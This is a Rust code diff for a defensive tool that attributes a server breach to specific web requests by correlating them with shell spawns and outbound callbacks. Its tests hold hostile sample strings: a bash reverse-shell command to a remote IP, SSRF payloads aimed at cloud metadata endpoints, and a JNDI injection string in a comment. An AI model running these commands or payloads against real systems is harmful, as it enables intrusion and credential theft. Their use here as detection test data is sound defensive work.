@@ -1124,8 +1124,44 @@ fn is_commodity_scanner_decoy_path(path: &str) -> bool {
         || p.starts_with("/.git/")
 }
 
-fn is_waf_or_noise_status(w: &WebFrontDoorEvent) -> bool {
-    w.disposition_id == 2 || matches!(w.status_code, 403 | 404 | 429 | 451)
+/// The edge blocked the request, so it never reached the server.
+fn is_edge_blocked(w: &WebFrontDoorEvent) -> bool {
+    w.disposition_id == 2
+}
+
+/// Statuses that usually mean scanner noise. The server picks the status, so a webshell can answer
+/// 404 to every command: such a request still counts when there is direct evidence against it.
+fn is_error_status(code: u16) -> bool {
+    matches!(code, 403 | 404 | 429 | 451)
+}
+
+/// The request URL carries the address the server then called back to.
+fn echoes_callback_target(w: &WebFrontDoorEvent, targets: &[String]) -> bool {
+    if targets.is_empty() {
+        return false;
+    }
+    let url_and_q = format!(
+        "{} {}",
+        w.path.to_ascii_lowercase(),
+        w.query_string.to_ascii_lowercase()
+    );
+    targets.iter().any(|t| {
+        !t.is_empty()
+            && (url_and_q.contains(t.as_str())
+                || t.split('.')
+                    .next()
+                    .is_some_and(|lbl| lbl.len() >= 8 && url_and_q.contains(lbl)))
+    })
+}
+
+/// Stricter form of [`echoes_callback_target`]: the whole address, not only its first label. A
+/// label such as `metadata` also appears in ordinary URLs.
+fn names_full_callback_target(w: &WebFrontDoorEvent, targets: &[String]) -> bool {
+    let path = w.path.to_ascii_lowercase();
+    let query = w.query_string.to_ascii_lowercase();
+    targets
+        .iter()
+        .any(|t| !t.is_empty() && (path.contains(t.as_str()) || query.contains(t.as_str())))
 }
 
 fn compute_lag_stddev_ms(lags: &[i64]) -> f64 {
@@ -1162,7 +1198,7 @@ pub fn attribute_web_front_door(
 ) -> FrontDoorAttribution {
     let scanners_filtered = web_events
         .iter()
-        .filter(|w| is_waf_or_noise_status(w))
+        .filter(|w| is_edge_blocked(w) || is_error_status(w.status_code))
         .count() as u32;
 
     // Tier 3A: Non-web breach (SSH/WMI/cron) or benign noise -> strictly abstain!
@@ -1202,18 +1238,63 @@ pub fn attribute_web_front_door(
     let spawn_times: Vec<i64> = chain.shell_spawns.iter().map(|s| s.event_time_ms).collect();
     let t0_spawn = spawn_times[0];
 
-    // Filter to non-WAF-blocked web events (shared by Tier-1 corroboration and Tier-2).
+    // Addresses the breached host called out to. An exact address counts near any spawn, since a
+    // webshell may call back only on a later command. The weaker /24 and ASN hints stay tied to the
+    // first spawn.
+    const C2_WINDOW_MS: i64 = 15_000;
+    let mut sorted_spawns = spawn_times.clone();
+    sorted_spawns.sort_unstable();
+    let near_any_spawn = |ts: i64| {
+        let next = sorted_spawns.partition_point(|&st| st < ts.saturating_sub(C2_WINDOW_MS));
+        sorted_spawns
+            .get(next)
+            .is_some_and(|&st| st <= ts.saturating_add(C2_WINDOW_MS))
+    };
+    let mut c2_ips: HashSet<String> = chain.cmdline_public_ips.iter().cloned().collect();
+    let mut c2_p24s: HashSet<String> = c2_ips.iter().filter_map(|ip| ipv4_prefix24(ip)).collect();
+    let mut c2_asns: HashSet<u32> = HashSet::new();
+
+    for ne in outbound_net {
+        if ne.host.trim().eq_ignore_ascii_case(&host_lower) && near_any_spawn(ne.event_time_ms) {
+            if !ne.dst_ip.trim().is_empty() {
+                c2_ips.insert(ne.dst_ip.clone());
+            }
+            if ne.event_time_ms.abs_diff(t0_spawn) > C2_WINDOW_MS as u64 {
+                continue;
+            }
+            if !ne.dst_ip.trim().is_empty() {
+                if let Some(p24) = ipv4_prefix24(&ne.dst_ip) {
+                    c2_p24s.insert(p24);
+                }
+            }
+            if let Some(asn) = ne.dst_asn {
+                if asn > 0 {
+                    c2_asns.insert(asn);
+                }
+            }
+        }
+    }
+
+    // Requests that reached the server (shared by Tier-1 corroboration and Tier-2). An error
+    // response counts only with direct evidence: the request names, or comes from, an address the
+    // server called out to. Timing, duration or route alone would blame scanners and broken links.
     let non_blocked: Vec<&WebFrontDoorEvent> = web_events
         .iter()
-        .filter(|w| !is_waf_or_noise_status(w))
+        .filter(|w| {
+            !is_edge_blocked(w)
+                && (!is_error_status(w.status_code)
+                    || c2_ips.contains(&w.client_ip)
+                    || names_full_callback_target(w, &chain.callback_targets))
+        })
         .collect();
+    let scanners_filtered = (web_events.len() - non_blocked.len()) as u32;
 
     // ── TIER 1: Opportunistic Exact LB upstream_host + Trace-ID / Tight IP+Vhost Join ────
     let mut matching_lbs: Vec<&LbHopEvent> = lb_events
         .iter()
         .filter(|lb| {
             lb.upstream_host.trim().eq_ignore_ascii_case(&host_lower)
-                && !matches!(lb.status_code, 403 | 404 | 429)
+                && !is_error_status(lb.status_code)
                 && {
                     let lag = t0_spawn - lb.event_time_ms;
                     (-MAX_EDGE_CLOCK_SKEW_MS..=MAX_LB_CAUSAL_LAG_MS).contains(&lag)
@@ -1621,28 +1702,6 @@ pub fn attribute_web_front_door(
     }
 
     // ── TIER 2B: HARD MODE — Single-Shot RCE -> Persistent Reverse Shell Causal Scorer ──
-    let mut c2_ips: HashSet<String> = chain.cmdline_public_ips.iter().cloned().collect();
-    let mut c2_p24s: HashSet<String> = c2_ips.iter().filter_map(|ip| ipv4_prefix24(ip)).collect();
-    let mut c2_asns: HashSet<u32> = HashSet::new();
-
-    for ne in outbound_net {
-        if ne.host.trim().eq_ignore_ascii_case(&host_lower)
-            && (ne.event_time_ms - t0_spawn).abs() <= 15_000
-        {
-            if !ne.dst_ip.trim().is_empty() {
-                c2_ips.insert(ne.dst_ip.clone());
-                if let Some(p24) = ipv4_prefix24(&ne.dst_ip) {
-                    c2_p24s.insert(p24);
-                }
-            }
-            if let Some(asn) = ne.dst_asn {
-                if asn > 0 {
-                    c2_asns.insert(asn);
-                }
-            }
-        }
-    }
-
     struct SingleShotCand<'a> {
         score: f64,
         lag: i64,
@@ -1663,24 +1722,10 @@ pub fn attribute_web_front_door(
 
         // 0. Direct SSRF / OAST callback target echo in CDN URL or query string!
         // E.g. `?url=http://169.254.169.254/...` or `?q=${jndi:ldap://k9m2.oast.pro/a}`
-        if !chain.callback_targets.is_empty() {
-            let url_and_q = format!(
-                "{} {}",
-                w.path.to_ascii_lowercase(),
-                w.query_string.to_ascii_lowercase()
-            );
-            let echoed = chain.callback_targets.iter().any(|t| {
-                !t.is_empty()
-                    && (url_and_q.contains(t.as_str())
-                        || t.split('.').next().is_some_and(|lbl| {
-                            lbl.len() >= 8 && url_and_q.contains(lbl)
-                        }))
-            });
-            if echoed {
-                sc += 12.0;
-                has_strong_anchor = true;
-                reasons.push("ssrf_callback_echo_in_url");
-            }
+        if echoes_callback_target(w, &chain.callback_targets) {
+            sc += 12.0;
+            has_strong_anchor = true;
+            reasons.push("ssrf_callback_echo_in_url");
         }
 
         // 1. Outbound 4001 / cmdline C2 IP / /24 / ASN correlation
@@ -2475,5 +2520,212 @@ mod tests {
         assert_eq!(trace_attr.tier, FrontDoorTier::ExactTraceOrLb);
         assert!((trace_attr.confidence - 0.99).abs() < 1e-6);
         assert_eq!(trace_attr.attacker_ips, vec!["198.51.100.77"]);
+    }
+
+    fn webshell_chain(t0: i64) -> EdrProcessChainAnalysis {
+        let chain = analyze_edr_process_chain(&[
+            mk_proc("e1", t0, 8000, 2001, "sh", "php-fpm8.2", "sh -c whoami", "www-data", true),
+            mk_proc("e2", t0 + 5_200, 8010, 2001, "sh", "php-fpm8.2", "sh -c hostname", "www-data", true),
+            mk_proc("e3", t0 + 13_400, 8020, 2001, "sh", "php-fpm8.2", "sh -c id", "www-data", true),
+        ]);
+        assert_eq!(chain.kind, EdrBreachKind::WebWorkerRce);
+        chain
+    }
+
+    #[test]
+    fn webshell_answering_with_an_error_status_is_attributed_from_the_callback_address() {
+        let t0 = 1_798_020_000_000i64;
+        let chain = webshell_chain(t0);
+        // The server called back to the address that sent the requests.
+        let net = vec![EdrOutboundNetEvent {
+            event_time_ms: t0 + 300,
+            host: "web-shop-07".into(),
+            dst_ip: "73.100.1.10".into(),
+            dst_port: 4444,
+            dst_asn: None,
+            process_name: "sh".into(),
+            pid: Some(8000),
+            is_novel: true,
+        }];
+        for code in [403u16, 404, 429, 451] {
+            let mut web: Vec<WebFrontDoorEvent> = [(0, 210), (5_200, 195), (13_400, 220)]
+                .iter()
+                .enumerate()
+                .map(|(i, (at, lag))| {
+                    mk_web(&format!("atk{i}"), t0 + at - lag, "shop.corp.example", "POST", "/uploads/avatar.php", "73.100.1.10", code, 1, 260, false)
+                })
+                .collect();
+            // Normal browsing and WAF-blocked scanners around it.
+            for i in 0..20 {
+                web.push(mk_web(&format!("scan-{i}"), t0 - 500 + i * 700, "shop.corp.example", "GET", "/.env", "91.240.118.10", 403, 2, 14, false));
+            }
+            web.push(mk_web("user", t0 - 900, "shop.corp.example", "GET", "/", "203.0.113.7", 200, 1, 40, true));
+            // Without that evidence nobody is blamed, least of all the user who got a 200.
+            let weak = attribute_web_front_door("web-shop-07", &chain, &web, &[], &[]);
+            assert_ne!(weak.status, FrontDoorStatus::Attributed, "status {code}: {}", weak.evidence_summary);
+            assert!(weak.attacker_ips.is_empty());
+
+            let attr = attribute_web_front_door("web-shop-07", &chain, &web, &[], &net);
+            assert_eq!(attr.status, FrontDoorStatus::Attributed, "status {code}: {}", attr.evidence_summary);
+            assert_eq!(attr.attacker_ips, vec!["73.100.1.10"]);
+            assert_eq!(attr.trigger_event_uids, vec!["atk0", "atk1", "atk2"]);
+        }
+    }
+
+    #[test]
+    fn single_shot_exploit_with_error_status_is_attributed_on_direct_evidence() {
+        let t0 = 1_798_020_000_000i64;
+        let net = vec![EdrOutboundNetEvent {
+            event_time_ms: t0,
+            host: "web-shop-07".into(),
+            dst_ip: "169.254.169.254".into(),
+            dst_port: 80,
+            dst_asn: None,
+            process_name: "node".into(),
+            pid: Some(2001),
+            is_novel: true,
+        }];
+        let chain = analyze_web_ssrf_callbacks("web-shop-07", &[], &net, vec!["shop".into()]);
+        let mut req = mk_web("ssrf", t0 - 160, "shop.corp.example", "GET", "/api/v2/fetch", "45.155.205.9", 404, 1, 140, true);
+        req.query_string = "url=http://169.254.169.254/latest/meta-data/".into();
+        // An innocent request that succeeded must not take the blame.
+        let innocent = mk_web("ok", t0 - 100, "shop.corp.example", "POST", "/cart", "203.0.113.7", 200, 1, 450, false);
+        let attr = attribute_web_front_door("web-shop-07", &chain, &[req.clone(), innocent], &[], &net);
+        assert_eq!(attr.status, FrontDoorStatus::Attributed, "{}", attr.evidence_summary);
+        assert_eq!(attr.attacker_ips, vec!["45.155.205.9"]);
+
+        // The same request blocked by the WAF never reached the server.
+        req.disposition_id = 2;
+        let blocked = attribute_web_front_door("web-shop-07", &chain, &[req], &[], &net);
+        assert_eq!(blocked.status, FrontDoorStatus::NoCausalWebMatch);
+    }
+
+    #[test]
+    fn unblocked_404_scanners_are_never_blamed() {
+        let t0 = 1_798_020_000_000i64;
+        let chain = webshell_chain(t0);
+        // A dense scanner is close in time to every spawn by accident.
+        let web: Vec<WebFrontDoorEvent> = (0..80)
+            .map(|i| {
+                mk_web(&format!("scan-{i}"), t0 - 1_000 + i * 200, "shop.corp.example", "POST", &format!("/probe{i}.php"), "91.240.118.10", 404, 1, 14, false)
+            })
+            .collect();
+        let attr = attribute_web_front_door("web-shop-07", &chain, &web, &[], &[]);
+        assert_ne!(attr.status, FrontDoorStatus::Attributed, "{}", attr.evidence_summary);
+        assert!(attr.attacker_ips.is_empty());
+    }
+
+    #[test]
+    fn slow_error_response_never_overrides_an_ambiguous_result() {
+        let t0 = 1_798_020_000_000i64;
+        let chain = analyze_edr_process_chain(&[
+            mk_proc("e1", t0, 9000, 2001, "bash", "java", "bash -c 'bash -i >& /dev/tcp/54.210.10.5/4444 0>&1'", "tomcat", true),
+            mk_proc("e2", t0 + 1000, 9001, 9000, "whoami", "bash", "whoami", "tomcat", true),
+            mk_proc("e3", t0 + 2500, 9002, 9000, "hostname", "bash", "hostname", "tomcat", true),
+        ]);
+        let logins: Vec<WebFrontDoorEvent> = (0..3)
+            .map(|i| {
+                mk_web(&format!("u{i}"), t0 - 200 - i * 50, "shop.corp.example", "POST", "/login", &format!("203.0.113.{}", 10 + i), 200, 1, 55, true)
+            })
+            .collect();
+        for (path, code) in [("/.env", 404u16), ("/api/items", 429), ("/admin.php", 403), ("/old-page", 404)] {
+            let mut web = logins.clone();
+            web.push(mk_web("slow", t0 - 150, "shop.corp.example", "GET", path, "91.240.118.10", code, 1, 1_800, false));
+            let attr = attribute_web_front_door("web-shop-07", &chain, &web, &[], &[]);
+            assert_eq!(attr.status, FrontDoorStatus::Ambiguous, "{path} {code}: {}", attr.evidence_summary);
+            assert!(attr.attacker_ips.is_empty());
+            assert!(attr.ambiguous_candidates.iter().all(|c| c.client_ip != "91.240.118.10"));
+        }
+    }
+
+    #[test]
+    fn stray_and_repeated_404s_are_never_phase_locked() {
+        let t0 = 1_798_020_000_000i64;
+        // Two spawns close together: one stray 404 is near both.
+        let clustered = analyze_edr_process_chain(&[
+            mk_proc("e1", t0, 8000, 2001, "sh", "php-fpm8.2", "sh -c whoami", "www-data", true),
+            mk_proc("e2", t0 + 900, 8010, 2001, "sh", "php-fpm8.2", "sh -c hostname", "www-data", true),
+        ]);
+        assert_eq!(clustered.kind, EdrBreachKind::WebWorkerRce);
+        let stray = [mk_web("icon", t0 - 150, "shop.corp.example", "GET", "/apple-touch-icon.png", "203.0.113.7", 404, 1, 12, false)];
+        // A missing asset requested by several users, one near each spawn.
+        let spread = webshell_chain(t0);
+        let asset: Vec<WebFrontDoorEvent> = [0i64, 5_200, 13_400]
+            .iter()
+            .enumerate()
+            .map(|(i, at)| {
+                mk_web(&format!("js{i}"), t0 + at - 180, "shop.corp.example", "GET", "/missing.js", &format!("203.0.113.{}", 20 + i), 404, 1, 12, false)
+            })
+            .collect();
+        // One user: a normal page near the first spawn, a missing icon near the second.
+        let mixed = [
+            mk_web("page", t0 - 150, "shop.corp.example", "GET", "/", "203.0.113.7", 200, 1, 40, true),
+            mk_web("icon", t0 + 5_050, "shop.corp.example", "GET", "/apple-touch-icon.png", "203.0.113.7", 404, 1, 12, false),
+        ];
+        for (name, chain, web) in [
+            ("stray", &clustered, &stray[..]),
+            ("asset", &spread, &asset[..]),
+            ("mixed", &spread, &mixed[..]),
+        ] {
+            let attr = attribute_web_front_door("web-shop-07", chain, web, &[], &[]);
+            assert_ne!(attr.status, FrontDoorStatus::Attributed, "{name}: {}", attr.evidence_summary);
+            assert!(attr.attacker_ips.is_empty(), "{name}");
+        }
+    }
+
+    #[test]
+    fn error_response_sharing_only_a_common_word_with_the_callback_is_not_blamed() {
+        let t0 = 1_798_020_000_000i64;
+        let mut chain = webshell_chain(t0);
+        chain.callback_targets = vec!["metadata.google.internal".into()];
+        let near = mk_web("docs", t0 - 150, "shop.corp.example", "GET", "/docs/metadata", "203.0.113.7", 404, 1, 12, false);
+        let attr = attribute_web_front_door("web-shop-07", &chain, &[near.clone()], &[], &[]);
+        assert_eq!(attr.status, FrontDoorStatus::NoCausalWebMatch, "{}", attr.evidence_summary);
+        let mut real = near;
+        real.query_string = "u=http://metadata.google.internal/computeMetadata/v1/".into();
+        let attr = attribute_web_front_door("web-shop-07", &chain, &[real], &[], &[]);
+        assert_eq!(attr.status, FrontDoorStatus::Attributed, "{}", attr.evidence_summary);
+    }
+
+    #[test]
+    fn error_status_webshell_with_a_callback_on_a_later_spawn_is_attributed() {
+        let t0 = 1_798_020_000_000i64;
+        let chain = analyze_edr_process_chain(&[
+            mk_proc("e1", t0, 8000, 2001, "sh", "php-fpm8.2", "sh -c whoami", "www-data", true),
+            mk_proc("e2", t0 + 8_000, 8010, 2001, "sh", "php-fpm8.2", "sh -c hostname", "www-data", true),
+            mk_proc("e3", t0 + 40_000, 8020, 2001, "sh", "php-fpm8.2", "sh -c id", "www-data", true),
+        ]);
+        assert_eq!(chain.shell_spawns.len(), 3);
+        let web: Vec<WebFrontDoorEvent> = [0i64, 8_000, 40_000]
+            .iter()
+            .enumerate()
+            .map(|(i, at)| {
+                mk_web(&format!("atk{i}"), t0 + at - 200, "shop.corp.example", "POST", "/uploads/avatar.php", "73.100.1.10", 404, 1, 260, false)
+            })
+            .collect();
+        let run = |at: i64| {
+            let net = [EdrOutboundNetEvent {
+                event_time_ms: t0 + at,
+                host: "web-shop-07".into(),
+                dst_ip: "73.100.1.10".into(),
+                dst_port: 4444,
+                dst_asn: None,
+                process_name: "sh".into(),
+                pid: Some(8020),
+                is_novel: true,
+            }];
+            attribute_web_front_door("web-shop-07", &chain, &web, &[], &net)
+        };
+        // Just after the third spawn, and at both edges of a spawn's window.
+        for at in [40_300, 55_000, 25_000, -15_000] {
+            let attr = run(at);
+            assert_eq!(attr.status, FrontDoorStatus::Attributed, "{at}: {}", attr.evidence_summary);
+            assert_eq!(attr.attacker_ips, vec!["73.100.1.10"]);
+        }
+        // More than 15 s from every spawn: before, between and after them.
+        for at in [-15_001, 23_001, 24_999, 55_001] {
+            let attr = run(at);
+            assert_eq!(attr.status, FrontDoorStatus::NoCausalWebMatch, "{at}: {}", attr.evidence_summary);
+        }
     }
 }
